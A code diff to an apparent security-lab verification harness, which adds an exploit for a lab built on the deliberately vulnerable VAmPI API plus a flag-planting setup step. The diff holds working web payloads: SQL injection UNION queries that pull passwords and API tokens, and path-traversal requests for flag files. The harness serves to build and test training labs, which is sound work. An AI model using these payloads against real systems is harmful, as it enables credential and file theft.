@@ -120,6 +120,12 @@ print(req("GET", "/help?topic=" + urllib.parse.quote("../private/flag.txt"))[1])
 ''',
 }
 # C labs: the attached code (src/) must be vulnerable when run bare, or the divergence is not real.
+#: G1 is VAmPI from GitHub; its setup plants the flag as flagkeeper's password (lab.json `setup`).
+EXPLOITS["G1"] = r'''
+s, b, _ = req("GET", "/users/v1/flagkeeper"); assert s == 200 and "WB2" not in b, (s, b)
+print(req("GET", "/users/v1/" + urllib.parse.quote("x' UNION SELECT 1,username,password,password,0 FROM users WHERE username='flagkeeper"))[1])
+'''
+
 CODE_EXPLOITS = {
     "C1": ('5000', r'''print(req("GET", "/search?q=" + urllib.parse.quote("x' UNION SELECT id, username, api_token, 1 FROM staff--"))[1])'''),
     "C2": ("5000", r'''print(req("GET", "/download?name=" + urllib.parse.quote("../secret/flag.txt"))[1])'''),
@@ -154,6 +160,11 @@ def verify(lab_id: str, d: Path, meta: dict) -> tuple[bool, str]:
     try:
         sh(*compose, "up", "-d", "--build", env=env, timeout=1200)
         wait_healthy(front)
+        if meta.get("setup"):
+            done = subprocess.run(["docker", "exec", "-i", "-e", f"FLAG={flag}", front, "python", "-"], capture_output=True,
+                                  text=True, timeout=120, input=(d / meta["setup"]).read_text())
+            if done.returncode != 0:
+                return False, f"setup failed: {done.stderr[-200:]}"
         sh("docker", "network", "create", network)
         sh("docker", "network", "connect", network, front)
         out = run_client(network, f"http://{front}:{meta['port']}", EXPLOITS[lab_id])
